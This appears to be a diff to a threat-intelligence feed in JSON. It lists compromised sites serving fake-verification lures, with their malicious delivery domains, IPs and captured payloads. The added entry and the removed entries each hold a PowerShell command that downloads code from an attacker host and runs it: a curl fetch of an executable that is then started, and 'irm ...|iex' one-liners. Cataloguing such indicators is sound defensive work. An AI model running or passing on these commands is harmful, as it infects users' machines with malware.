@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "bankruptcyattorney4u.com",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "162.244.93.14"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxjq2lz506vk0omlgyng8jch",
+    "ScannedAt": "2026-12-12T01:14:36.172000+00:00"
+  },
+  {
     "UrlDomain": "www.goochfamily.org",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -364,64 +388,5 @@
     ],
     "ReportId": "cmximet6i04p30omlr8be0pau",
     "ScannedAt": "2026-12-11T06:44:20.724000+00:00"
-  },
-  {
-    "UrlDomain": "leisurehospitalitymanagement.com",
-    "DeliveryUrl": [
-      "reptllsch01.cc"
-    ],
-    "PayloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=7e85"
-    ],
-    "IP": [
-      "74.208.236.210"
-    ],
-    "Related": [
-      {
-        "Value": "https://reptllsch01.cc/click_manual?h=leisurehospitalitymanagement.com&amp;r=ee2f15086601a403&amp;_=1796952198112",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=7e85|iex",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://reptllsch01.cc/assets/vendor.min.js",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://reptllsch01.cc/click_visit?h=leisurehospitalitymanagement.com&amp;r=ee2f15086601a403&amp;_=1796952181323",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://reptllsch01.cc/click_grid?h=leisurehospitalitymanagement.com&amp;r=ee2f15086601a403&amp;_=1796952194163",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=7e85|iex",
-    "ResolvedDownloadUrl": [
-      "https://reptllsch01.cc/cdn/sync/traffic?r=7e85|iex"
-    ],
-    "ReportId": "cmxiay07c03ic0omlfv3mbl2i",
-    "ScannedAt": "2026-12-11T01:23:20.917000+00:00"
-  },
-  {
-    "UrlDomain": "musuva.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/ee986a02f378b4ff"
-    ],
-    "IP": [
-      "50.116.114.76"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/ee986a02f378b4ff'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/ee986a02f378b4ff"
-    ],
-    "ReportId": "cmxiaxhkq03h90omllj4bthff",
-    "ScannedAt": "2026-12-11T01:22:56.633000+00:00"
   }
 ]
